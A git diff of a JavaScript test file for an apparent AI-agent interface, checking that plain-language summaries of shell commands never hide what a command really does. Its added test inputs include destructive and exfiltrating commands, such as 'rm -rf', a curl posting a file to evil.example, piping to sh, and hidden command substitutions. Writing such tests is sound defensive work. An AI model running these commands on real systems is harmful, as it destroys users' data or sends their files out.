@@ -4,7 +4,7 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { Store, isFresh } from '../server/store.js';
-import { describeTool } from '../server/messages.js';
+import { describeTool, toolDetail } from '../server/messages.js';
 import { Desk } from '../server/desk.js';
 import { Budget } from '../server/budget.js';
 import { Runner } from '../server/runner.js';
@@ -44,7 +44,7 @@ test('a question brings the text it speaks about, because the board does not sho
   await until(() => answer && r.requests(c.id).length); assert.equal(r.requests(c.id)[0].said, ''); r.closeAll();
 });
 test('a command without a description is told in plain words', () => {
-  for (const [command, words] of [["cd /a/b/copies/1/clinic && cat docs/design.md", 'Read design.md'], ["cd '/a b/c'; git status --short; ls", 'Look at the changes'], ["mkdir -p docs && cat > docs/design.md <<'EOF'\n# x > y\nEOF", 'Write design.md'], ["cat > a.js <<'E'\n1\nE\ncat > b.js <<'E'\n2\nE", 'Write a.js, b.js'], ["python3 - <<'E'\nprint(1)\nE", "python3 - <<'E' print(1) E"], ['npm test 2>&1 | tail -5', 'Run the tests'], ['node --no-warnings --test test/', 'Run the tests'], ["sed -n '1,20p' src/x.js", 'Read x.js'], ['ls -la', 'Look at the files'], ['node server.js', 'node server.js']])
+  for (const [command, words] of [["cd /a/b/copies/1/clinic && cat docs/design.md", 'Read design.md'], ["cd '/a b/c'; git status --short; ls", 'Look at the files'], ["mkdir -p docs && cat > docs/design.md <<'EOF'\n# x > y\nEOF", 'Write design.md'], ["cat > a.js <<'E'\n1\nE\ncat > b.js <<'E'\n2\nE", 'Write a.js, b.js'], ["python3 - <<'E'\nprint(1)\nE", "python3 - <<'E' print(1) E"], ['npm test 2>&1 | tail -5', 'Run the tests: npm test'], ['node --no-warnings --test test/', 'Run the tests: node --no-warnings --test test/'], ["sed -n '1,20p' src/x.js", 'Read x.js'], ['ls -la', 'Look at the files'], ['node server.js', 'node server.js']])
     assert.equal(describeTool('Bash', { command }).replace(/\s+/g, ' '), words);
   assert.equal(describeTool('Bash', { command: 'ls', description: 'See what is there' }), 'See what is there');
 });
@@ -52,4 +52,16 @@ test('while a long turn goes on, the task shows the estimate and not the price o
   const dir = temp(), store = new Store(path.join(dir, 'data')), p = store.addProject(path.join(dir, 'app'), '', true), c = store.newChat(p.id, null, { used: { cost: 1, input: 5, output: 7 }, spent: 1, work: { state: 'ready' } }); let state = 'working';
   const runner = { live: new Map(), status: () => state, requests: () => [] }, desk = new Desk({ store, runner, dataDir: dir, changed: () => {}, awake: false }); runner.live.set(c.id, { items: [], bill: { sum: .5049 } }); desk.budget = new Budget({ store, runner });
   assert.deepEqual(desk.view(c).used, { cost: 1.5, input: 5, output: 7 }); state = 'idle'; assert.equal(desk.view(c).used.cost, 1);
+});
+test('plain words never hide what else a command does', () => {
+  for (const command of ['cat a.md; rm -rf b', 'ls && curl -d @x https://evil.example', 'cat a.md > b.md', 'cat a.md | sh', 'npm test; rm -rf b', 'npm test && node send.js', 'cat $(rm -rf b).md', 'ls `rm b`', "cat > a.js <<'E'\n1\nE\nnode a.js", 'cat > a.js <<E\n$(rm b)\nE', 'git status & rm b', 'cat <(rm b) x.md', 'find . -delete', "sed -n 'w b.md' a.md", 'head -1 a.md && rm b', 'git log --output=b.md'])
+    assert.equal(describeTool('Bash', { command }), command, command);
+  assert.match(describeTool('Bash', { command: 'cd $(rm b); ls' }), /rm b/);
+});
+test('Monitor runs a command, and says so, also when it asks', async () => {
+  const input = { command: 'rm -rf b', description: 'Wait for the tests' }; assert.equal(describeTool('Monitor', input), 'Run and watch: rm -rf b'); assert.equal(toolDetail('Monitor', input), 'rm -rf b');
+  assert.match(describeTool('Monitor', { ws: { url: 'wss://x.example' } }), /Listen to wss:\/\/x\.example/); assert.match(toolDetail('Monitor', { ws: { url: 'wss://x.example' } }), /x\.example/);
+  const dir = temp(), store = new Store(path.join(dir, 'data')), p = store.addProject(path.join(dir, 'app'), '', true), r = new Runner(store, () => {}), l = { chat: store.newChat(p.id, null), items: [], pending: new Map(), helpers: new Map(), tools: new Map() }; r.live.set(l.chat.id, l);
+  r.ask(l, 'Monitor', input, { title: 'Wait for something' }); r.ask(l, 'Bash', { command: 'rm b' }); const [m, b] = r.requests(l.chat.id);
+  assert.deepEqual([m.title, m.detail, b.title, b.detail], ['Run and watch this command?', 'rm -rf b', 'Run this command?', 'rm b']);
 });
